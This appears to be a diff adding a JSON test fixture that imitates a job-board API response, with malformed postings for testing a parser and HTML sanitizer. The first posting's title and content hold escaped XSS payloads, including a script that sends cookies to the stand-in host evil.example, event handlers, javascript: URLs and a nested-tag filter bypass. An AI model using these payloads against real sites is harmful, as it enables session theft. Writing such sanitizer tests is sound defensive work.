@@ -1,0 +1,68 @@
+{
+  "jobs": [
+    {
+      "id": 9000001,
+      "title": "Software Engineer <script>alert(1)</script>",
+      "absolute_url": "https://job-boards.greenhouse.io/contosoapps/jobs/9000001?gh_src=abc&utm_source=x",
+      "location": { "name": "Toronto, ON" },
+      "company_name": "Contoso Apps",
+      "first_published": "2026-11-01T09:00:00-05:00",
+      "updated_at": "2026-11-02T09:00:00-05:00",
+      "content": "&lt;p&gt;Build things.&lt;/p&gt;&lt;script&gt;fetch('https://evil.example/steal?c='+document.cookie)&lt;/script&gt;&lt;iframe src=&quot;https://evil.example&quot;&gt;inside iframe&lt;/iframe&gt;&lt;p onclick=&quot;alert(2)&quot;&gt;Click &lt;a href=&quot;javascript:alert(3)&quot;&gt;here&lt;/a&gt;&lt;/p&gt;&lt;scr&lt;script&gt;x&lt;/script&gt;ipt&gt;alert(4)&lt;/script&gt;&lt;style&gt;body{display:none}&lt;/style&gt;&lt;svg onload=alert(5)&gt;&lt;circle/&gt;&lt;/svg&gt;&lt;!-- hidden &lt;script&gt;alert(6)&lt;/script&gt; --&gt;&lt;p&gt;We use TypeScript &amp;amp; Node.&lt;/p&gt;&amp;lt;script&amp;gt;alert(7)&amp;lt;/script&amp;gt;"
+    },
+    {
+      "id": 9000002,
+      "title": "",
+      "absolute_url": "https://job-boards.greenhouse.io/contosoapps/jobs/9000002",
+      "location": { "name": "Vancouver, BC" },
+      "content": "missing title"
+    },
+    {
+      "id": 9000003,
+      "title": "Data Analyst",
+      "location": { "name": "Calgary, AB" },
+      "content": "missing absolute_url"
+    },
+    {
+      "id": 9000004,
+      "title": "Platform Engineer",
+      "absolute_url": "javascript:alert(1)",
+      "location": { "name": "Ottawa, ON" }
+    },
+    {
+      "id": 9000005,
+      "title": "Internal Tools Developer",
+      "absolute_url": "https://localhost/jobs/9000005",
+      "location": { "name": "Ottawa, ON" }
+    },
+    {
+      "id": 9000006,
+      "title": "Senior Backend Engineer",
+      "absolute_url": "https://job-boards.greenhouse.io/contosoapps/jobs/9000006",
+      "location": { "name": "Remote, US" },
+      "content": "&lt;p&gt;US only.&lt;/p&gt;"
+    },
+    {
+      "id": 9000007,
+      "title": "Développeur(se) logiciel principal(e)",
+      "absolute_url": "https://job-boards.greenhouse.io/contosoapps/jobs/9000007",
+      "location": { "name": "Montréal (Hybrid)" },
+      "content": "&lt;p&gt;Nous sommes à la recherche d'un(e) développeur(se) logiciel principal(e) pour rejoindre notre équipe de Montréal. Vous serez responsable de la conception et du développement de nos services infonuagiques.&lt;/p&gt;&lt;p&gt;Exigences : cinq années d'expérience en développement, une excellente maîtrise du français et de l'anglais, et la capacité de travailler dans un environnement hybride.&lt;/p&gt;"
+    },
+    {
+      "id": 9000008,
+      "title": "Quality Engineer",
+      "absolute_url": "http://job-boards.greenhouse.io/contosoapps/jobs/9000008",
+      "location": null,
+      "offices": [{ "name": "Halifax", "location": "Halifax, Nova Scotia, Canada" }],
+      "first_published": "garbage"
+    },
+    {
+      "title": "No id at all",
+      "absolute_url": "https://job-boards.greenhouse.io/contosoapps/jobs/x"
+    },
+    "a string where a posting should be",
+    null
+  ],
+  "meta": { "total": 11 }
+}
